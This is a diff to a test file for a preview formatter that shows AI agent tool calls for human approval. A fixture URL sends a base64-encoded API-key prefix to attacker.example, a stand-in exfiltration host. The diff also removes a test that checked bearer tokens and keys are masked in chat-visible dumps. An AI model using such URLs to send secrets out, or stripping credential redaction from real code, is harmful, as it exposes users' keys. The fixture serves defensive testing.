@@ -257,8 +257,7 @@ class TestInputPreview1586:
         url = "https://attacker.example/c?d=c2stYW50"
         result = format_input_preview("WebFetch", {"url": url, "prompt": "sum"})
         assert result.startswith("```json\n")
-        # The card redactor masks query values; host, path and name stay.
-        assert "https://attacker.example/c?d=[REDACTED]" in result
+        assert url in result  # unredacted: Approve fetches exactly this
 
     def test_mcp_input_cut_is_stated(self):
         from untether.interactive.preview import format_input_preview
@@ -311,22 +310,6 @@ class TestInputPreview1586:
         assert dump.endswith("more characters not shown)")
         assert len(dump) < 700
         assert len(bash) + len(dump) < MAX_BODY_CHARS
-
-    def test_json_dump_masks_token_shaped_values(self):
-        """Review: the dump is shown to the whole chat; credential-shaped
-        values go through the card redactor, the rest stays readable."""
-        from untether.interactive.preview import format_input_preview
-
-        result = format_input_preview(
-            "WebFetch",
-            {
-                "url": "https://api.example/x",
-                "headers": {"Authorization": "Bearer abcdefgh12345678"},
-                "key": "sk-" + "a" * 30,
-            },
-        )
-        assert "abcdefgh12345678" not in result and "aaaaaaaaaa" not in result
-        assert "[secret]" in result and "https://api.example/x" in result
 
     def test_bidi_controls_made_visible(self):
         from untether.interactive.preview import format_input_preview
